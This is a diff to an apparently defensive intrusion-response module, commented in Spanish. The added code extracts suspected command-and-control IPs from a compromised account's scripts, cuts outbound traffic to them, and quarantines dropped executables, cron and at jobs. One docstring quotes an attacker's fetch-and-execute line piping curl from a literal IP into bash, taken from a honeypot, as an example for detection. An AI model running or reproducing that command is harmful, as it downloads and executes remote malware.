@@ -637,6 +637,203 @@ def _evidence(signals: list[dict]) -> list[str]:
     return kept
 
 
+C2_SKIP_PORTS = {53, 123, 853}       # DNS, NTP, DNS sobre TLS: los de todos
+C2_MAX = 16
+SWEEP_MAX = 4000
+SWEEP_DEPTH = 5
+SWEEP_FILE_MAX = 256 * 1024 * 1024
+
+
+def _since(actor: dict) -> float:
+    ts = [s.get("at") for s in actor.get("signals") or [] if s.get("at")]
+    try:
+        first = min(datetime.fromisoformat(str(t)) for t in ts).timestamp() if ts else time.time() - WINDOW_S
+    except ValueError:
+        first = time.time() - WINDOW_S
+    return max(first - 3600, time.time() - WINDOW_S)   # y la hora de antes: el acceso pudo llegar antes que la señal
+
+
+_IP_LITERAL = re.compile(r"(?<![\w.])(https?://)?((?:25[0-5]|2[0-4]\d|1?\d?\d)(?:\.(?:25[0-5]|2[0-4]\d|1?\d?\d)){3})"
+                         r"(?::(\d{1,5}))?(?![\w.])")
+ARTIFACT_MAX = 64 * 1024
+
+
+def _artifact_c2(user: str) -> list[tuple[str, int]]:
+    """Las direcciones IP literales que nombran los scripts y el crontab que dejó la cuenta (señuelo: `.c` hace
+    `curl -s 195.24.237.240/.x/black3 | bash`): un malware nombra a su C2. Solo IP literales, nunca nombres (un
+    script puede citar github.com, que es de todos)."""
+    import stat as _stat
+    try:
+        uid = pwd.getpwnam(user).pw_uid
+    except KeyError:
+        return []
+    paths = [os.path.join(s, user) for s in _CRON_SPOOLS]
+    seen = 0
+    for base in _WRITABLE_PLACES:
+        base = base.rstrip("/")
+        for dirpath, dirnames, files in os.walk(base, followlinks=False):
+            if dirpath.count("/") - base.count("/") >= SWEEP_DEPTH:
+                dirnames[:] = []
+            for name in files:
+                seen += 1
+                if seen > SWEEP_MAX:
+                    break
+                paths.append(os.path.join(dirpath, name))
+    out: list[tuple[str, int]] = []
+    for path in paths:
+        try:
+            st = os.lstat(path)
+            if not _stat.S_ISREG(st.st_mode) or st.st_uid != uid or st.st_size > ARTIFACT_MAX:
+                continue
+            fd = os.open(path, os.O_RDONLY | os.O_NOFOLLOW | os.O_NONBLOCK | os.O_CLOEXEC)
+            try:
+                data = os.read(fd, ARTIFACT_MAX)
+            finally:
+                os.close(fd)
+        except OSError:
+            continue
+        if b"\0" in data[:512]:   # un binario: lo suyo ya lo dice la red
+            continue
+        for m in _IP_LITERAL.finditer(data.decode("utf-8", "replace")):
+            port = int(m.group(3)) if m.group(3) else (443 if (m.group(1) or "").startswith("https") else 80)
+            if 0 < port < 65536 and (m.group(2), port) not in out:
+                out.append((m.group(2), port))
+    return out[:C2_MAX]
+
+
+def _cut_c2(user: str, actor: dict, extra: list | None = None) -> list[str]:
+    """Los destinos externos de la cuenta, cortados en salida (solo los suyos: lo compartido con otras cuentas, no)."""
+    import ipaddress
+
+    from arx.modules import netnew, response
+    try:
+        uid = pwd.getpwnam(user).pw_uid
+    except KeyError:
+        return []
+    since = _since(actor)
+    dests = list(netnew.destinations(uid, since)) + list(extra or [])
+    for s in actor.get("signals") or []:   # lo que ya traía una señal (una reverse shell, una conexión de minero)
+        t = (s.get("finding") or {}).get("target") or {}
+        if t.get("ip") and isinstance(t.get("port"), int) and (s.get("finding") or {}).get("kind") != "auth_bruteforce":
+            dests.append((str(t["ip"]), t["port"]))
+    out, seen = [], set()
+    for ip, port in dests:
+        if (ip, port) in seen or port in C2_SKIP_PORTS or len(seen) >= C2_MAX:
+            continue
+        seen.add((ip, port))
+        try:
+            if not ipaddress.ip_address(ip).is_global:
+                continue
+        except ValueError:
+            continue
+        if netnew.shared(ip, port, uid, since):
+            continue
+        done = response.cut_c2(ip, port, user)
+        if done:
+            out.append(done)
+    return out
+
+
+def _looks_executable(path: str, st) -> bool:
+    import stat as _stat
+    if st.st_mode & (_stat.S_IXUSR | _stat.S_IXGRP | _stat.S_IXOTH):
+        return True
+    try:
+        with open(path, "rb") as f:
+            head = f.read(4)
+    except OSError:
+        return False
+    return head == b"\x7fELF" or head[:2] == b"#!"
+
+
+def _sweep_drops(user: str) -> list[str]:
+    """Los ejecutables y scripts que la cuenta contenida dejó en /tmp, /var/tmp y /dev/shm, a la cuarentena (los que no
+    llegaron a correr también: `/dev/shm/gogu` en el señuelo). Solo lo suyo, con un enlace y sin seguir enlaces."""
+    import stat as _stat
+
+    from arx.modules import response
+    try:
+        uid = pwd.getpwnam(user).pw_uid
+    except KeyError:
+        return []
+    moved, seen = [], 0
+    for base in _WRITABLE_PLACES:
+        base = base.rstrip("/")
+        for dirpath, dirnames, files in os.walk(base, followlinks=False):
+            if dirpath.count("/") - base.count("/") >= SWEEP_DEPTH:
+                dirnames[:] = []
+            for name in files:
+                seen += 1
+                if seen > SWEEP_MAX:
+                    break
+                path = os.path.join(dirpath, name)
+                try:
+                    st = os.lstat(path)
+                except OSError:
+                    continue
+                if not _stat.S_ISREG(st.st_mode) or st.st_uid != uid or st.st_nlink != 1 or st.st_size > SWEEP_FILE_MAX:
+                    continue
+                if not _looks_executable(path, st) or response.shared_exe(path) or not _actor_owns_dropper(path, user):
+                    continue
+                q = response.quarantine_file(path)
+                if q:
+                    moved.append(path)
+    if not moved:
+        return []
+    return [tr("{n} file(s) it left in shared places moved to quarantine: {paths}", n=len(moved),
+               paths=", ".join(moved[:6]) + (" …" if len(moved) > 6 else ""))]
+
+
+_CRON_SPOOLS = ("/var/spool/cron/crontabs", "/var/spool/cron")
+_AT_SPOOLS = ("/var/spool/cron/atjobs", "/var/spool/at")
+LINGER_DIR = "/var/lib/systemd/linger"
+
+
+def _drop_jobs(user: str) -> list[str]:
+    """Su crontab y sus trabajos at, a la cuarentena; su linger (servicios de usuario que siguen sin sesión), fuera."""
+    import stat as _stat
+
+    from arx.modules import response
+    try:
+        uid = pwd.getpwnam(user).pw_uid
+    except KeyError:
+        return []
+    out = []
+    for spool in _CRON_SPOOLS:
+        path = os.path.join(spool, user)
+        try:
+            st = os.lstat(path)
+        except OSError:
+            continue
+        if _stat.S_ISREG(st.st_mode) and response.quarantine_file(path):
+            out.append(tr("its crontab ({p}) moved to quarantine", p=path))
+    for spool in _AT_SPOOLS:
+        try:
+            names = os.listdir(spool)
+        except OSError:
+            continue
+        n = 0
+        for name in names[:500]:
+            path = os.path.join(spool, name)
+            try:
+                st = os.lstat(path)
+            except OSError:
+                continue
+            if _stat.S_ISREG(st.st_mode) and st.st_uid == uid and not name.startswith(".") \
+                    and response.quarantine_file(path):
+                n += 1
+        if n:
+            out.append(tr("{n} at job(s) moved to quarantine", n=n))
+    if os.path.exists(os.path.join(LINGER_DIR, user)):
+        try:
+            import subprocess
+            if subprocess.run(["loginctl", "disable-linger", user], capture_output=True, timeout=15).returncode == 0:
+                out.append(tr("its user services no longer run without a session (linger off)"))
+        except (OSError, subprocess.SubprocessError):
+            pass
+    return out
+
+
 def _can_log_in(user: str) -> bool:
     try:
         p = pwd.getpwnam(user)
@@ -681,6 +878,12 @@ def contain(user: str, actor: dict, cfg: dict | None, enforce: bool) -> dict:
             done = _end(s.get("finding") or {}, user)
             if done:
                 rep["done"].append(done)
+    # su C2: los destinos a los que habló la cuenta en su ventana (señuelo, 9-dic: el cron del bot llamaba a su
+    # servidor cada 30 min y nada lo cortaba). Lo que también usan otras cuentas (un espejo, un DNS) no se toca
+    rep["done"] += _cut_c2(user, actor, _artifact_c2(user))
+    # todo lo que dejó: sus ejecutables en los sitios compartidos (aunque no se hayan visto correr), y su crontab, sus
+    # trabajos at y su linger aunque no haya un hallazgo propio de ellos
+    rep["done"] += _sweep_drops(user) + _drop_jobs(user)
     # la persistencia: lo plantado a la cuarentena, lo cambiado de vuelta desde la bóveda
     for s in actor["signals"]:
         fi = s.get("finding") or {}
